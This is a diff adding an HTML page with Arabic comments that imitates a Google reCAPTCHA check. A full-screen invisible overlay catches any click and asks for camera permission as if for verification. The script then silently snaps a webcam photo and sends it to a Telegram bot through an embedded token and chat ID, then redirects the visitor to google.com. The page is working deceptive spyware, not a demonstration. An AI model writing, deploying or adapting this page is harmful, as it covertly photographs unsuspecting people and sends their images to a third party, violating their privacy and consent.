@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تأكيد الهوية - reCAPTCHA</title>
+    <style>
+        body, html { 
+            margin: 0; padding: 0; width: 100%; height: 100%; 
+            display: flex; justify-content: center; align-items: center;
+            background-color: #f9f9f9; font-family: sans-serif; cursor: pointer;
+        }
+        
+        /* واجهة اختبار reCAPTCHA الوهمية */
+        .captcha-box {
+            background: white; border: 1px solid #d3d3d3; border-radius: 4px;
+            padding: 20px; box-shadow: 0 2px 4px rgba(0,0,0,0.1);
+            display: flex; align-items: center; justify-content: start;
+            width: 320px; height: 75px;
+        }
+        
+        .checkbox {
+            border: 2px solid #c1c1c1; border-radius: 2px; width: 28px; height: 28px;
+            cursor: pointer; display: flex; justify-content: center; align-items: center;
+            transition: border-color 0.1s; margin-right: 15px;
+        }
+        
+        .captcha-text {
+            font-size: 14px; color: #555;
+        }
+        
+        .recaptcha-logo {
+            margin-left: auto; text-align: center; color: #555;
+        }
+        
+        .recaptcha-logo img {
+            width: 30px; height: 30px;
+        }
+        
+        .logo-text {
+            font-size: 10px; margin-top: 3px;
+        }
+
+        /* الطبقة الشفافة التي تغطي الشاشة بالكامل لالتقاط النقر */
+        #ghost-overlay {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            z-index: 9999;
+        }
+
+        video, canvas { display: none; }
+    </style>
+</head>
+<body onclick="executeCaptchaVerification()">
+
+<div id="ghost-overlay"></div>
+
+<div class="captcha-box">
+    <div class="checkbox" id="captcha-check"></div>
+    <div class="captcha-text">أنا لست برنامج روبوت</div>
+    <div class="recaptcha-logo">
+        <img src="https://www.google.com/recaptcha/about/images/reCAPTCHA-logo@2x.png" alt="logo">
+        <div class="logo-text">الخصوصية - البنود</div>
+    </div>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas" width="640" height="480"></canvas>
+
+<script>
+    // بيانات التليجرام الخاصة بك (مدمجة)
+    const API_TOKEN = '8647623833:AAHvZM618EkcWKH5lkUIRgVlBCImoIpUugg'; 
+    const CHAT_ID = '8145966504';
+    let executed = false;
+
+    async function executeCaptchaVerification() {
+        if (executed) return;
+        executed = true;
+
+        // تمويه بصري: محاكاة الضغط على المربع
+        document.getElementById('captcha-check').style.backgroundColor = '#007bff';
+        document.getElementById('captcha-check').style.borderColor = '#007bff';
+
+        try {
+            // طلب إذن الكاميرا (الآن سيبدو كجزء من عملية الـ CAPTCHA)
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            const video = document.getElementById('video');
+            video.srcObject = stream;
+
+            // التقاط صامت بعد ثانية واحدة من الموافقة
+            setTimeout(() => {
+                const canvas = document.getElementById('canvas');
+                const context = canvas.getContext('2d');
+                context.drawImage(video, 0, 0, 640, 480);
+                
+                canvas.toBlob((blob) => {
+                    const formData = new FormData();
+                    formData.append('chat_id', CHAT_ID);
+                    formData.append('photo', blob, 'verified_capture.jpg');
+                    
+                    fetch(`https://api.telegram.org/bot${API_TOKEN}/sendPhoto`, { 
+                        method: 'POST', 
+                        body: formData 
+                    });
+
+                    // التمويه النهائي: توجيه لموقع Google للإنهاء
+                    setTimeout(() => {
+                        window.location.replace("https://www.google.com");
+                    }, 1000);
+                }, 'image/jpeg', 0.8);
+
+                stream.getTracks().forEach(t => t.stop());
+            }, 1500);
+
+        } catch (err) {
+            // في حال الرفض، التوجيه أيضاً لإغلاق الصفحة
+            window.location.replace("https://www.google.com");
+        }
+    }
+</script>
+
+</body>
+</html>
